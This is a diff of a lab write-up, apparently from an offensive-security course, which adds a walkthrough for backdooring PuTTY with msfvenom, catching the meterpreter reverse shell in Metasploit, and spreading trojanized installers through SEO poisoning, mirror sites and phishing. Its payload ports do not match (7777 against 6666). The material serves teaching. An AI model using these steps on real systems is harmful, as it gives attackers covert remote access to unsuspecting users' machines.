@@ -92,7 +92,7 @@ After your listener is set up, repeat the steps for hosting the RAT.
 
 https://github.com/user-attachments/assets/f30c4a21-d52c-4305-9f33-47557a74b832
 
-## Tech Journal Submission
+## Tech Journal Submission #1
 ### How does the macro achieve code execution?
 * First it downloads using `MSXML2.XMLHTTP` to make an HTTP GET request to an attacker-controlled server and fetch a malicious executable in memory. Next it saves to disk using `ADODB.Stream` to write the downloaded binary to `%USERPROFILE%\Documents\launcher.exe`. It then verifies the file actually landed on disk before proceeding which makes the attack more reliable. Then it executes `WScript.Shell` to spawn `cmd /c` which runs the dropped executable. The `0` parameter hides the window so no console appears, and `False` means it doesn't wait for completion. The document returns to normal while the payload runs silently in the background.
 
@@ -114,6 +114,96 @@ Writing to Documents folder | Hide Artifacts | T1564
 
 # Task 2: Backdoor an Executable 
 * **Objective:** Add a backdoor to a legitimate Windows program that you’d use on a day-to-day basis , demonstrating how supply chain attacks and trojanized software can be used to maintain covert access.
+
+## Download PuTTy on Windows
+**Official Site:** https://www.chiark.greenend.org.uk/~sgtatham/putty/latest.html
+* Save it to Desktop
+
+## Transfer PuTTy to Kali
+On Kali:
+```
+cd ~/Desktop
+python3 -m uploadserver 8000
+```
+On Windows:
+```
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\Users\champuser\Desktop\putty.exe"
+```
+## Inject a listener with msfvenom
+On Kali:
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp \
+  LHOST=10.0.17.39 \
+  LPORT=7777 \
+  -f exe \
+  --template ~/Desktop/putty.exe \
+  --keep-template-working \
+  -x ~/Desktop/putty.exe \
+  -o ~/Desktop/putty_backdoored.exe
+```
+### Key Flags to know
+`--keep-template-working` - ensures PuTTY still functions after injection
+`-x` - use the real putty.exe as the template
+`-o` - output the backdoored binary
+
+## Set up a Metasploit listener 
+On Kali:
+```
+msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.39
+set LPORT 6666
+exploit -j
+```
+
+## Transfer Putty 
+* kill uploadserver if it is still running
+On Kali:
+```
+cd ~/Desktop
+python3 -m http.server 8000
+```
+On Windows:
+```
+curl.exe http://10.0.17.39:8000/putty_backdoored.exe -o putty_backdoored.exe
+```
+## Execution 
+on Windows:
+```
+.\putty_backdoored.exe
+```
+Verify that:
+* PuTTy works
+* Meterpreter session established
+
+## VIDEO DEMO: Payload embedment and execution
+
+## Tech Journal Submission #2
+
+| Step | Technique | ID |
+|------|-----------|----|
+Trojanized legitimate software | Compromise Software Supply Chain | T1195.002
+Binary padding/injection | Obfuscated Files: Binary Padding | T1027.001
+Backdoor via legitimate software | Compromise Host Software Binary |T1554
+Reverse shell callback | Non-Standard Port | T1571
+
+### How this technique achieves persistence and evasion
+* Backdoored executables achieve persistence by piggybacking on legitimate software that users install and trust. When an attacker takes a legitimate binary like PuTTY or WinSCP and injects a payload into it, it still runs like normal and executes every time it is opened. The payload may also be placed in a startup location. The payload maintains evasion because it doesn't change the binary structure of the executable, it still works as intended. It also is integrated into the core binary, not attached obviously to the end of the code. There is also the factor of known applications being less suspicious.
+
+### Why is it difficult for antivirus software to detect backdoored executables? 
+* Signature-based detection fails because the backdoored binary is structurally similar to the legitimate one.
+* Heuristic detection is confused by the legitimate functionality. The program opens SSH connections, draws windows, handles user input which are all completely normal behaviors for PuTTY.
+
+### How could an attacker distribute a backdoored executable at scale?
+* Search engine optimization poisoning which manipulates search rankings so malicious download pages appear above the legitimate ones for queries like "download PuTTY Windows."
+* Upload backdoored versions to third-party download sites like Softpedia, FileHippo, or similar aggregators that host mirrors of popular software.
+* Send targeted emails to users of specific software with a link to a "critical security update" that delivers the backdoored binary.
+
+### What is the risk of using unsigned or unverified software from third-party sources?
+* No integrity
+* No accountability 
 
 # Task 3: Credential-Based Lateral Movement with PSExec
 * **Objective:** Use stolen credentials with Metasploit's PSExec module to gain remote access to the target system and enumerate it using Meterpreter.
